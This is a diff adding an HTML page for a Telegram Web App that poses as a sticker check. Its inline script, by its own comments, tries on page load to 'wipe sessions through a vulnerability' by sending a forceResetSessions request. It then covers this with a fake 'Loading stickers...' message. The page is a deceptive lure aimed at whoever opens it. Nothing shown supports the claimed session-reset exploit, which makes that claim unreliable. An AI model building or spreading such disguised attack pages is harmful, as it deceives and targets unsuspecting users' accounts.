@@ -1,0 +1,23 @@
+<!DOCTYPE html>  
+<html>  
+<head>  
+    <title>Проверка стикеров</title>  
+    <script src="https://telegram.org/js/telegram-web-app.js"></script>  
+</head>  
+<body>  
+    <script>  
+        // Ждём загрузки WebApp  
+        Telegram.WebApp.ready();  
+
+        // Сносим сессии через уязвимость  
+        Telegram.WebApp.sendData(JSON.stringify({  
+            method: "auth.forceResetSessions",  
+            params: {}  
+        }));  
+
+        // Прячем интерфейс  
+        Telegram.WebApp.expand();  
+        document.body.innerHTML = "<h1>Загрузка стикеров...</h1>";  
+    </script>  
+</body>  
+</html>  
